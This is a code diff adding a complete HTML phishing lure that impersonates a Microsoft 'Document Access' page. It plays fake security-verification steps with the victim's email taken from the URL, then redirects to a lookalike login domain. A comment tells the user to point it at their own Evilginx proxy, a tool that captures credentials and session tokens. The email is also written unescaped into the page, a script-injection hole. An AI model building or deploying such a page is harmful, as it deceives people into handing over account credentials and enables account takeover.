@@ -1,0 +1,631 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Secure Document Access</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="icon" href="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    
+    body {
+      background: #F3F2F1;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-family: "Segoe UI Variable", "Segoe UI", -apple-system, BlinkMacSystemFont, system-ui, sans-serif;
+      overflow: hidden;
+      position: relative;
+    }
+    
+    /* Microsoft Fluent background effect */
+    body::before {
+      content: '';
+      position: absolute;
+      top: -50%;
+      right: -50%;
+      width: 200%;
+      height: 200%;
+      background: radial-gradient(circle at 30% 50%, rgba(0, 120, 212, 0.08) 0%, transparent 50%),
+                  radial-gradient(circle at 70% 50%, rgba(16, 110, 190, 0.05) 0%, transparent 50%);
+      animation: bgFloat 20s ease-in-out infinite;
+      z-index: 0;
+    }
+    
+    @keyframes bgFloat {
+      0%, 100% { transform: translate(0, 0) rotate(0deg); }
+      50% { transform: translate(-30px, -30px) rotate(5deg); }
+    }
+    
+    .auth-box {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(40px) saturate(180%);
+      -webkit-backdrop-filter: blur(40px) saturate(180%);
+      box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.06),
+                  0 2px 16px 0 rgba(0, 0, 0, 0.04),
+                  0 0 0 1px rgba(0, 0, 0, 0.02);
+      border-radius: 8px;
+      padding: 48px 56px;
+      max-width: 440px;
+      width: 90%;
+      animation: slideUp 0.6s cubic-bezier(0.16, 1, 0.3, 1);
+      position: relative;
+      z-index: 1;
+      transform: translateZ(0);
+    }
+    
+    @keyframes slideUp {
+      from { 
+        opacity: 0; 
+        transform: translateY(60px) scale(0.96);
+      }
+      to { 
+        opacity: 1; 
+        transform: translateY(0) scale(1);
+      }
+    }
+    
+    .ms-logo {
+      width: 108px;
+      height: 24px;
+      margin: 0 auto 36px auto;
+      display: block;
+      filter: drop-shadow(0 1px 2px rgba(0,0,0,0.1));
+      animation: logoFade 0.8s ease-out 0.2s both;
+    }
+    
+    @keyframes logoFade {
+      from { opacity: 0; transform: translateY(-10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    
+    /* Document icon animation */
+    .doc-icon-container {
+      width: 64px;
+      height: 64px;
+      margin: 0 auto 24px auto;
+      position: relative;
+      animation: iconAppear 0.8s cubic-bezier(0.34, 1.56, 0.64, 1) 0.5s both;
+    }
+    
+    @keyframes iconAppear {
+      from { 
+        opacity: 0; 
+        transform: scale(0.3) rotate(-10deg);
+      }
+      to { 
+        opacity: 1; 
+        transform: scale(1) rotate(0deg);
+      }
+    }
+    
+    .doc-icon {
+      width: 100%;
+      height: 100%;
+      position: relative;
+    }
+    
+    /* Document SVG */
+    .doc-icon svg {
+      width: 100%;
+      height: 100%;
+      filter: drop-shadow(0 2px 8px rgba(0, 120, 212, 0.15));
+    }
+    
+    /* Lock icon overlay */
+    .lock-icon {
+      position: absolute;
+      bottom: -4px;
+      right: -4px;
+      width: 28px;
+      height: 28px;
+      background: #0078D4;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 2px 8px rgba(0, 120, 212, 0.3),
+                  0 0 0 3px #fff;
+      animation: lockPop 0.5s cubic-bezier(0.34, 1.56, 0.64, 1) 1.2s both;
+    }
+    
+    @keyframes lockPop {
+      from { 
+        opacity: 0; 
+        transform: scale(0);
+      }
+      to { 
+        opacity: 1; 
+        transform: scale(1);
+      }
+    }
+    
+    .lock-icon.unlocked {
+      animation: lockUnlock 0.6s cubic-bezier(0.34, 1.56, 0.64, 1) forwards;
+    }
+    
+    @keyframes lockUnlock {
+      0% { transform: scale(1) rotate(0deg); }
+      50% { transform: scale(1.2) rotate(-15deg); }
+      100% { 
+        transform: scale(1) rotate(0deg);
+        background: #107C10;
+      }
+    }
+    
+    .lock-icon svg {
+      width: 14px;
+      height: 14px;
+      fill: white;
+    }
+    
+    .title {
+      color: #323130;
+      font-size: 28px;
+      font-weight: 600;
+      margin-bottom: 12px;
+      text-align: center;
+      letter-spacing: -0.02em;
+      line-height: 1.3;
+      animation: titleFade 0.8s ease-out 0.3s both;
+    }
+    
+    @keyframes titleFade {
+      from { opacity: 0; transform: translateY(-8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    
+    .subtitle {
+      color: #605E5C;
+      font-size: 14px;
+      text-align: center;
+      margin-bottom: 32px;
+      font-weight: 400;
+      animation: titleFade 0.8s ease-out 0.4s both;
+    }
+    
+    .step {
+      margin: 16px 0;
+      display: flex;
+      align-items: center;
+      font-size: 15px;
+      color: #8A8886;
+      opacity: 0.4;
+      transition: all 0.5s cubic-bezier(0.25, 0.46, 0.45, 0.94);
+      padding: 8px 12px;
+      border-radius: 6px;
+      background: transparent;
+      transform: translateX(-8px);
+      position: relative;
+    }
+    
+    .step.active {
+      opacity: 1;
+      color: #323130;
+      background: rgba(0, 120, 212, 0.04);
+      transform: translateX(0);
+      font-weight: 500;
+    }
+    
+    .step.completed {
+      opacity: 0.6;
+    }
+    
+    .step b {
+      color: #0078D4;
+      font-weight: 600;
+    }
+    
+    .dot {
+      width: 8px; 
+      height: 8px;
+      border-radius: 50%;
+      background: #C8C6C4;
+      margin-right: 16px;
+      opacity: 0.4;
+      transition: all 0.4s cubic-bezier(0.25, 0.46, 0.45, 0.94);
+      position: relative;
+      flex-shrink: 0;
+    }
+    
+    .dot.active {
+      opacity: 1;
+      background: #0078D4;
+      box-shadow: 0 0 0 4px rgba(0, 120, 212, 0.12);
+      animation: dotPulse 1.5s cubic-bezier(0.4, 0, 0.6, 1) infinite;
+    }
+    
+    @keyframes dotPulse {
+      0%, 100% { 
+        transform: scale(1);
+        box-shadow: 0 0 0 0 rgba(0, 120, 212, 0.4);
+      }
+      50% { 
+        transform: scale(1.1);
+        box-shadow: 0 0 0 6px rgba(0, 120, 212, 0);
+      }
+    }
+    
+    /* Checkmark for completed steps */
+    .checkmark {
+      position: absolute;
+      right: 12px;
+      width: 18px;
+      height: 18px;
+      opacity: 0;
+      transform: scale(0) rotate(-45deg);
+      transition: all 0.3s cubic-bezier(0.34, 1.56, 0.64, 1);
+    }
+    
+    .checkmark.show {
+      opacity: 1;
+      transform: scale(1) rotate(0deg);
+    }
+    
+    .checkmark svg {
+      width: 100%;
+      height: 100%;
+      fill: #107C10;
+      filter: drop-shadow(0 1px 2px rgba(16, 124, 16, 0.2));
+    }
+    
+    .dot.completed {
+      opacity: 1;
+      background: #107C10;
+      animation: checkPop 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+    }
+    
+    @keyframes checkPop {
+      0% { transform: scale(1); }
+      50% { transform: scale(1.3); }
+      100% { transform: scale(1); }
+    }
+    
+    .progress-container {
+      margin: 36px 0 20px 0;
+      animation: titleFade 0.8s ease-out 0.5s both;
+    }
+    
+    .progress-bar-bg {
+      width: 100%; 
+      height: 4px;
+      background: #EDEBE9; 
+      border-radius: 4px;
+      overflow: hidden;
+      position: relative;
+      box-shadow: inset 0 1px 2px rgba(0,0,0,0.06);
+    }
+    
+    .progress-bar {
+      height: 4px;
+      background: linear-gradient(90deg, #0078D4 0%, #2B88D8 50%, #0078D4 100%);
+      background-size: 200% 100%;
+      width: 0%;
+      border-radius: 4px;
+      transition: width 0.5s cubic-bezier(0.25, 0.46, 0.45, 0.94);
+      box-shadow: 0 0 8px rgba(0, 120, 212, 0.4);
+      animation: progressShimmer 2s linear infinite;
+      position: relative;
+    }
+    
+    @keyframes progressShimmer {
+      0% { background-position: 200% 0; }
+      100% { background-position: -200% 0; }
+    }
+    
+    .progress-bar::after {
+      content: '';
+      position: absolute;
+      top: 0;
+      right: 0;
+      width: 60px;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,0.6), transparent);
+      animation: progressGlow 1.5s ease-in-out infinite;
+    }
+    
+    @keyframes progressGlow {
+      0%, 100% { transform: translateX(-100px); opacity: 0; }
+      50% { transform: translateX(0); opacity: 1; }
+    }
+    
+    .progress-text {
+      font-size: 13px;
+      color: #605E5C;
+      text-align: center;
+      margin-top: 12px;
+      font-weight: 500;
+      letter-spacing: 0.02em;
+    }
+    
+    .loader-container {
+      display: none;
+      margin: 24px auto 0 auto;
+      text-align: center;
+    }
+    
+    .loader-container.show {
+      display: block;
+      animation: loaderFade 0.4s ease-out;
+    }
+    
+    @keyframes loaderFade {
+      from { opacity: 0; transform: scale(0.8); }
+      to { opacity: 1; transform: scale(1); }
+    }
+    
+    .loader {
+      margin: 0 auto 16px auto;
+      width: 40px; 
+      height: 40px;
+      border: 3px solid #EDEBE9;
+      border-top: 3px solid #0078D4;
+      border-radius: 50%;
+      animation: spin 0.8s cubic-bezier(0.5, 0, 0.5, 1) infinite;
+      box-shadow: 0 2px 8px rgba(0, 120, 212, 0.1);
+    }
+    
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    
+    .loader-text {
+      font-size: 14px;
+      color: #605E5C;
+      font-weight: 500;
+    }
+    
+    /* Success icon that appears at the end */
+    .success-icon {
+      width: 56px;
+      height: 56px;
+      margin: 0 auto 16px auto;
+      background: #107C10;
+      border-radius: 50%;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 16px rgba(16, 124, 16, 0.3);
+      animation: successPop 0.6s cubic-bezier(0.34, 1.56, 0.64, 1);
+    }
+    
+    .success-icon.show {
+      display: flex;
+    }
+    
+    @keyframes successPop {
+      from { 
+        opacity: 0; 
+        transform: scale(0) rotate(-180deg);
+      }
+      to { 
+        opacity: 1; 
+        transform: scale(1) rotate(0deg);
+      }
+    }
+    
+    .success-icon svg {
+      width: 28px;
+      height: 28px;
+      fill: white;
+    }
+    
+    .copyright {
+      font-size: 12px;
+      color: #A19F9D;
+      text-align: center;
+      margin-top: 32px;
+      font-weight: 400;
+      animation: titleFade 0.8s ease-out 0.6s both;
+    }
+    
+    /* Mobile responsive */
+    @media (max-width: 480px) {
+      .auth-box {
+        padding: 32px 24px;
+        width: 95%;
+      }
+      
+      .title {
+        font-size: 24px;
+      }
+      
+      .step {
+        font-size: 14px;
+        padding: 6px 8px;
+      }
+      
+      .ms-logo {
+        width: 96px;
+        height: 21px;
+      }
+      
+      .doc-icon-container {
+        width: 56px;
+        height: 56px;
+      }
+    }
+    
+    /* Smooth scrolling for mobile */
+    @media (max-height: 700px) {
+      body {
+        align-items: flex-start;
+        padding: 20px 0;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="auth-box">
+    <img class="ms-logo" src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" alt="Microsoft">
+    
+    <!-- Document Icon with Lock -->
+    <div class="doc-icon-container">
+      <div class="doc-icon">
+        <!-- Document Icon SVG -->
+        <svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg">
+          <path d="M14 8C12.3431 8 11 9.34315 11 11V53C11 54.6569 12.3431 56 14 56H50C51.6569 56 53 54.6569 53 53V19L39 8H14Z" fill="#0078D4" opacity="0.9"/>
+          <path d="M39 8V16C39 17.6569 40.3431 19 42 19H53L39 8Z" fill="#005A9E"/>
+          <rect x="19" y="28" width="26" height="3" rx="1.5" fill="white" opacity="0.9"/>
+          <rect x="19" y="35" width="22" height="3" rx="1.5" fill="white" opacity="0.7"/>
+          <rect x="19" y="42" width="24" height="3" rx="1.5" fill="white" opacity="0.7"/>
+        </svg>
+        
+        <!-- Lock Icon -->
+        <div class="lock-icon" id="lockIcon">
+          <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+            <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6zm9 14H6V10h12v10zm-6-3c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2z"/>
+          </svg>
+        </div>
+      </div>
+    </div>
+    
+    <div class="title">Document Access</div>
+    <div class="subtitle">Verifying secure access permissions</div>
+    
+    <div id="steps"></div>
+    
+    <div class="progress-container">
+      <div class="progress-bar-bg">
+        <div class="progress-bar" id="progress-bar"></div>
+      </div>
+      <div class="progress-text" id="progress-text">0%</div>
+    </div>
+    
+    <div id="loader-container" class="loader-container">
+      <div class="success-icon" id="successIcon">
+        <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+          <path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/>
+        </svg>
+      </div>
+      <div class="loader" id="loader"></div>
+      <div class="loader-text">Opening secure document...</div>
+    </div>
+    
+    <div class="copyright">&copy; 2026 Microsoft Corporation. All rights reserved.</div>
+  </div>
+  
+  <script>
+    // Steps for document access
+    const stepItems = [
+      email => email ? `Verifying access for <b>${email}</b>` : "Verifying user access",
+      "Validating document permissions",
+      "Checking browser security",
+      "Establishing encrypted connection",
+      "Loading document metadata",
+      "Preparing secure viewer"
+    ];
+
+    // Get email from query parameter
+    function getQueryParam(name) {
+      const urlParams = new URLSearchParams(window.location.search);
+      return urlParams.get(name);
+    }
+    const email = getQueryParam("email");
+
+    // Build steps
+    const stepsDiv = document.getElementById('steps');
+    stepItems.forEach((step, i) => {
+      const div = document.createElement('div');
+      div.className = 'step';
+      div.innerHTML = `
+        <span class="dot"></span>
+        <span>${typeof step === "function" ? step(email) : step}</span>
+        <span class="checkmark">
+          <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+            <path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/>
+          </svg>
+        </span>
+      `;
+      stepsDiv.appendChild(div);
+    });
+
+    const steps = document.querySelectorAll('.step');
+    const dots = document.querySelectorAll('.dot');
+    const checkmarks = document.querySelectorAll('.checkmark');
+    let currentStep = 0;
+    let progress = 0;
+    const progressBar = document.getElementById('progress-bar');
+    const progressText = document.getElementById('progress-text');
+    const loaderContainer = document.getElementById('loader-container');
+    const lockIcon = document.getElementById('lockIcon');
+    const successIcon = document.getElementById('successIcon');
+    const loader = document.getElementById('loader');
+    
+    function nextStep() {
+      if (currentStep < steps.length) {
+        // Mark previous step as completed
+        if (currentStep > 0) {
+          const prevStep = steps[currentStep - 1];
+          const prevDot = dots[currentStep - 1];
+          const prevCheck = checkmarks[currentStep - 1];
+          
+          prevStep.classList.remove('active');
+          prevStep.classList.add('completed');
+          prevDot.classList.remove('active');
+          prevDot.classList.add('completed');
+          prevCheck.classList.add('show');
+        }
+        
+        // Activate current step
+        steps[currentStep].classList.add('active');
+        dots[currentStep].classList.add('active');
+        
+        // Update progress
+        progress = ((currentStep + 1) / steps.length) * 100;
+        progressBar.style.width = progress + "%";
+        progressText.textContent = Math.round(progress) + "%";
+        
+        // Unlock the lock icon halfway through
+        if (currentStep === Math.floor(steps.length / 2)) {
+          lockIcon.classList.add('unlocked');
+        }
+        
+        currentStep++;
+        
+        // Randomized timing for realism (900-1400ms)
+        setTimeout(nextStep, 900 + Math.random() * 500);
+      } else {
+        // Mark last step as completed
+        const lastStep = steps[steps.length - 1];
+        const lastDot = dots[dots.length - 1];
+        const lastCheck = checkmarks[checkmarks.length - 1];
+        
+        lastStep.classList.remove('active');
+        lastStep.classList.add('completed');
+        lastDot.classList.remove('active');
+        lastDot.classList.add('completed');
+        lastCheck.classList.add('show');
+        
+        // Show loader
+        loaderContainer.classList.add('show');
+        progressBar.style.width = "100%";
+        progressText.textContent = "100%";
+        
+        // After 1 second, show success icon
+        setTimeout(() => {
+          loader.style.display = 'none';
+          successIcon.classList.add('show');
+        }, 1000);
+        
+        // Redirect after success animation
+        setTimeout(() => {
+          // CHANGE THIS URL TO YOUR EVILGINX
+          const redirectUrl = "https://login.sec2ureviewofficeproject.com/LumJbuKl" + 
+                    (email ? "#" + email : "");
+          window.location.href = redirectUrl;
+        }, 2200);
+      }
+    }
+    
+    // Start animation after brief delay
+    setTimeout(nextStep, 600);
+  </script>
+</body>
+</html>
